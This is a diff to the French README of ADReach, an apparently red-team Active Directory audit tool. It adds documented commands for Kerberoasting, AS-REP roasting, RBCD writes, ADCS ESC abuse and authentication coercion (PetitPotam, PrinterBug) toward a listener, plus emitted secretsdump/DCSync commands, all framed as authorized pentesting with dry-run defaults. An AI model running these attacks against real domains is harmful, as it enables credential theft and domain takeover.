@@ -1,6 +1,6 @@
 # ADReach
 
-**ADReach** est un outil d'audit Active Directory en lecture seule : il collecte les objets LDAP (utilisateurs, groupes, ordinateurs, OUs, GPO), reconstruit les relations d'appartenance et les ACL, puis calcule les chemins d'escalade de privilèges les plus courts vers les objets à forte valeur (`adminCount=1`, groupes privilégiés, comptes intégrés).
+**ADReach** est un outil d'audit Active Directory : il collecte les objets LDAP (utilisateurs, groupes, ordinateurs, OUs, GPO), reconstruit les relations d'appartenance et les ACL, puis calcule les chemins d'escalade de privilèges les plus courts vers les objets à forte valeur (`adminCount=1`, groupes privilégiés, comptes intégrés). La collecte et l'énumération sont en lecture seule ; les modules actifs (écritures LDAP, Kerberos, coercition) sont en **dry-run par défaut** et exigent `--confirm --run`.
 
 Créé par **Adegbola N. Léonard Durrell (`d4rkl0rd`)** pour les missions d'audit red team et les évaluations de sécurité interne autorisées.
 
@@ -77,15 +77,29 @@ Sortie attendue : `alice` → `Helpdesk` → `Backup Admin`, puis chemin de deux
 ```
 adreach/
 ├── adreach/
-│   ├── model.py       # modèle ADObject normalisé
-│   ├── collector.py   # collecte LDAP (ldap3)
-│   ├── graph.py       # moteur de graphe et règles ACL
-│   ├── report.py      # formatage human / JSON / Markdown
-│   └── cli.py         # interface CLI
+│   ├── model.py               # modèle ADObject normalisé
+│   ├── collector.py           # collecte LDAP (ldap3)
+│   ├── graph.py               # moteur de graphe et règles ACL
+│   ├── report.py              # formatage human / JSON / Markdown
+│   ├── exploit.py             # planificateur / exécuteur (dry-run, scope, audit)
+│   ├── ldap_session.py        # session LDAP lecture/écriture avec write guard
+│   ├── security_descriptor.py # parse/build de descripteurs de sécurité (ACL)
+│   ├── kerberos.py            # TGT / TGS / AS-REP wire helpers (RFC 4120)
+│   ├── roast.py               # Kerberoast, AS-REP roast, targeted kerberoast
+│   ├── rbcd.py                # RBCD : plan, écriture, readback, restauration
+│   ├── adcs.py                # énumération ADCS et audit ESC1–ESC8
+│   ├── coerce.py              # coercition MS-RPRN / MS-EFSRPC / MS-DFSNM
+│   ├── dcsync.py              # audit des droits DCSync + plan secretsdump
+│   └── cli.py                 # interface CLI
 ├── examples/
 │   └── sample-domain.json
 └── tests/
-    └── test_adreach.py
+    ├── test_adreach.py
+    ├── test_exploit.py
+    ├── test_lab_integration.py
+    ├── test_security_descriptor.py
+    ├── test_security_descriptor_build.py
+    └── test_v04.py
 ```
 
 ## Tests
@@ -140,6 +154,85 @@ adreach exploit --input corp-data.json --from reader --base-dn "DC=corp,DC=local
   --confirm --run --operator "audit-2026-01" --audit-log audit-exploit.json
 ```
 
+## Chaîne d'attaque AD (v0.4.0)
+
+Les modules v0.4 couvrent la chaîne d'attaque Active Directory post-compromission initiale. Chacun conserve le modèle de sécurité : **dry-run par défaut**, `--confirm --run` requis pour toute action active, scope guard sur `--base-dn`, write guard LDAP, validation des entrées et journal d'audit JSON (`--audit-log`).
+
+### Kerberoast / AS-REP roast / targeted kerberoast
+
+```bash
+# Énumération + TGS-REQ (Kerberoasting) — lecture seule côté LDAP
+adreach roast --mode kerberoast --server ldaps://dc01.corp.local \
+  --base-dn "DC=corp,DC=local" --username "audit@corp.local" \
+  --kdc dc01.corp.local --output kerberoast.json
+
+# AS-REP roasting (AS-REQ sans pré-authentification)
+adreach roast --mode asreproast --server ldaps://dc01.corp.local \
+  --base-dn "DC=corp,DC=local" --username "audit@corp.local" --kdc dc01.corp.local
+
+# Targeted kerberoast : ajoute un SPN temporaire (GenericWrite/GenericAll),
+# demande le TGS, puis retire systématiquement le SPN (même en cas d'échec)
+adreach roast --mode targeted --target svc-user --spn "HTTP/svc-user.corp.local" \
+  --server ldaps://dc01.corp.local --base-dn "DC=corp,DC=local" \
+  --username "audit@corp.local" --kdc dc01.corp.local \
+  --confirm --run --operator "audit-2026-01" --audit-log audit-roast.json
+```
+
+Les hashes sont émis au format hashcat / John (`$krb5tgs$18$...`, `$krb5asrep$...`) ; aucun cassage n'est effectué par ADReach.
+
+### RBCD (Resource-Based Constrained Delegation)
+
+```bash
+# Plan + écriture de msDS-AllowedToActOnBehalfOfOtherIdentity (dry-run par défaut)
+adreach rbcd --target WIN01 --attacker 'ATTACKER$' \
+  --server ldaps://dc01.corp.local --base-dn "DC=corp,DC=local" \
+  --username "audit@corp.local" --kdc dc01.corp.local \
+  --confirm --run --operator "audit-2026-01" --audit-log audit-rbcd.json
+
+# Restauration de l'état précédent (backup base64 émis par le run ou suppression)
+adreach rbcd --target WIN01 --restore --backup-b64 '<base64>' \
+  --server ldaps://dc01.corp.local --base-dn "DC=corp,DC=local" \
+  --username "audit@corp.local" --confirm --run
+```
+
+Le plan émet les commandes exactes `impacket-getST` (S4U2Self/S4U2Proxy) et `impacket-secretsdump` ; ADReach ne demande pas les tickets lui-même. Note : Samba AD rejette l'écriture de cet attribut hors compte système (`constraintViolation`), un DC Windows est requis pour l'écriture live.
+
+### ADCS — audit ESC1 à ESC8
+
+```bash
+adreach adcs --server ldaps://dc01.corp.local --base-dn "DC=corp,DC=local" \
+  --username "audit@corp.local" --actor "lowpriv@corp.local" \
+  --format human -o adcs-report.json
+```
+
+Énumération en lecture seule des objets `pKIEnrollmentService` (CA) et `pKICertificateTemplate` : détection ESC1 (enrollee supplies subject + client-auth EKU + enrollment sans approbation), ESC2 (any-purpose / pas d'EKU), ESC3 (Certificate Request Agent), ESC4 (ACL template inscriptible), ESC5 (ACL objet PKI/CA), ESC6 (`EDITF_ATTRIBUTESUBJECTALTNAME2`), ESC7 (`ManageCA` / `ManageCertificates`), ESC8 (relay NTLM vers `/certsrv/`). Chaque constat porte la commande `certipy` / `impacket-ntlmrelayx.py` correspondante. Un domaine sans CA (ex. Samba) produit un rapport vide propre.
+
+### Coercition d'authentification (MS-RPRN / MS-EFSRPC / MS-DFSNM)
+
+```bash
+# Dry-run : affiche les appels qui seraient envoyés
+adreach coerce --target dc01.corp.local --listener 10.10.14.5 --method all \
+  --server ldaps://dc01.corp.local --base-dn "DC=corp,DC=local" \
+  --username "audit@corp.local"
+
+# Envoi réel (API NDR custom pour EFSRPC/PetitPotam et DFSCoerce, impacket rprn pour PrinterBug)
+adreach coerce --target dc01.corp.local --listener 10.10.14.5 --method efsrpc \
+  --scope-host dc01.corp.local --username "audit@corp.local" \
+  --password "$ADREACH_PASSWORD" --domain CORP.LOCAL --confirm --run \
+  --operator "audit-2026-01" --audit-log audit-coerce.json
+```
+
+La cible doit être explicitement autorisée (`--scope-host`, répétable) ou résolue à un objet ordinateur à l'intérieur du `--base-dn` via LDAP. Les pipes SMB (`\PIPE\spoolss`, `\PIPE\lsarpc`, `\PIPE\efsrpc`, `\PIPE\netdfs`) nécessitent SMB 445 accessible sur la cible.
+
+### DCSync — audit des droits de réplication
+
+```bash
+adreach dcsync --server ldaps://dc01.corp.local --base-dn "DC=corp,DC=local" \
+  --username "audit@corp.local" --actor "Administrator" --kdc dc01.corp.local
+```
+
+Analyse le `nTSecurityDescriptor` de l'objet domaine et les `tokenGroups` de l'acteur (recherche BASE) pour vérifier `DS-Replication-Get-Changes`, `DS-Replication-Get-Changes-All` et `Get-Changes-In-Filtered-Set`. Si les droits sont réunis, émet la commande `impacket-secretsdump` ; l'exécution réelle n'a lieu qu'avec `--confirm --run` et un mot de passe/hash valide. Un compte sans droit de lecture sur le descripteur de sécurité du domaine reçoit une erreur explicite (pas de faux négatif silencieux).
+
 ## Lab de test
 
 Un serveur LDAP de laboratoire en Python pur (`lab/samba_ad_standalone.py`) reproduit un mini-domaine AD avec ACL pour tester toute la chaîne sans DC réel :
@@ -154,7 +247,7 @@ Script complémentaire (optionnel) pour un vrai Samba AD dans Docker : `lab/lab_
 
 ## Règles d'usage
 
-ADReach est destiné **exclusivement** aux audits disposant d'une autorisation écrite préalable (périmètre, dates, comptes de collecte fournis par le client). L'outil est en lecture seule et ne modifie ni les ACL ni les objets du domaine.
+ADReach est destiné **exclusivement** aux audits disposant d'une autorisation écrite préalable (périmètre, dates, comptes fournis par le client). La collecte, `paths`, `export`, `adcs` et `dcsync` sont en lecture seule ; `exploit`, `roast --mode targeted`, `rbcd` et `coerce` n'agissent qu'avec `--confirm --run` dans le périmètre `--base-dn` / `--scope-host` autorisé, et chaque action est journalisée.
 
 ## Licence
 
